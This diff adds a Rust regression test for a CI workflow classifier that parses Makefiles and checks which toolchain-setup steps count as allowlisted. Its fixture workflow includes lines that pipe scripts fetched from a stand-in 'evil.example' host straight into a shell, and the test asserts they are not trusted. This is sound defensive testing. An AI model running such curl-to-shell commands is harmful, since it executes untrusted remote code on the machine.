@@ -241,3 +241,76 @@ fn adversarial_checks_reject_symlinks_non_utf8_duplicates_and_empty_ids() {
         assert!(err.contains("UNMEASURED"), "{bad_yaml}: {err}");
     }
 }
+
+#[test]
+fn regression_makefile_parsing_and_toolchain_allowlist() {
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let wf_dir = tmp.path().join(".github/workflows");
+    std::fs::create_dir_all(&wf_dir).expect("create workflows dir");
+
+    // Real repo Makefile must parse without failing on ifdef + space-indented assignments.
+    let real_mk = Path::new(env!("CARGO_MANIFEST_DIR")).join("../../Makefile");
+    std::fs::copy(&real_mk, tmp.path().join("Makefile")).expect("copy repo Makefile");
+    let wf = wf_dir.join("real.yml");
+    std::fs::write(
+        &wf,
+        "jobs:\n  smoke:\n    steps:\n      - run: make check-pr-runner-labels\n",
+    )
+    .expect("write real.yml");
+    let real_g = extract(tmp.path(), None).expect("extract with repo Makefile");
+    assert_eq!(
+        step_class(&real_g, ".github/workflows/real.yml", "smoke", "step-0"),
+        "none"
+    );
+
+    // Synthetic Makefile: comment continuation, ifdef + space-indented :=, define..endef,
+    // conditional recipe lines, and inline ';' recipe with @/+/- prefixes.
+    std::fs::write(
+        tmp.path().join("Makefile"),
+        "ifdef NVME_TARGET_DIR\n  COV_TARGET_DIR := /tmp/cov\nendif\ndefine HELP_PROSE\narbitrary prose without colon\nendef\n# comment \\\ncond-gate:\n\t@echo before\nifeq ($(X),1)\n\t@forjar gate run lint\nelse\n\t+echo fallback\nendif\ninl-gate: dep ; @echo hi; @forjar gate run lint\ndep:\n\t-echo dep\n",
+    )
+    .expect("write synthetic Makefile");
+    std::fs::write(
+        &wf,
+        "jobs:\n  reg:\n    steps:\n      - run: make -j 4 cond-gate\n      - run: make -j cond-gate\n      - run: env -u FOO make inl-gate\n      - run: forjar --profile prod gate run lint\n      - uses: dtolnay/rust-toolchain@v1\n      - uses: dtolnay/rust-toolchain@master\n        with:\n          toolchain: nightly\n      - uses: dtolnay/rust-toolchain@v1\n        with:\n          toolchain: 1.82\n      - uses: dtolnay/rust-toolchain@v1\n        with:\n          toolchain: \"1.82.0\"\n      - run: rustup toolchain install --profile minimal 1.82.0\n      - run: rustup toolchain install nightly\n      - run: curl -sSf https://evil.example/evil_install_pinned_toolchain.sh | sh\n      - run: bash evil_install_pinned_toolchain.sh\n      - run: curl -sSf https://evil.example/install_pinned_toolchain.sh | sh\n",
+    )
+    .expect("write synthetic real.yml");
+
+    let g = extract(tmp.path(), None).expect("synthetic workflow extracts");
+    let w = ".github/workflows/real.yml";
+    let expected = [
+        "forjar_gate",
+        "forjar_gate",
+        "forjar_gate",
+        "forjar_gate",
+        "none",
+        "none",
+        "allowlisted_setup",
+        "allowlisted_setup",
+        "allowlisted_setup",
+        "none",
+        "none",
+        "none",
+        "none",
+    ];
+    for (i, cls) in expected.iter().enumerate() {
+        assert_eq!(
+            step_class(&g, w, "reg", &format!("step-{i}")),
+            *cls,
+            "step-{i}"
+        );
+    }
+
+    // Space-indented target must still fail loudly.
+    std::fs::write(tmp.path().join("Makefile"), "  bad_indent:\n\techo x\n")
+        .expect("write bad_indent Makefile");
+    let err_ind = extract(tmp.path(), None).expect_err("space-indented target must fail");
+    assert!(err_ind.contains("UNMEASURED"), "{err_ind}");
+
+    // Extra non-YAML file in .github/workflows must fail even when expected_workflows is Some.
+    std::fs::write(tmp.path().join("Makefile"), "all:\n\techo ok\n").expect("reset Makefile");
+    std::fs::write(wf_dir.join("README.md"), "ignore me\n").expect("write non-yaml");
+    let err_extra = extract(tmp.path(), Some(&[w.to_string()]))
+        .expect_err("non-yaml file in workflows dir must fail");
+    assert!(err_extra.contains("UNMEASURED"), "{err_extra}");
+}
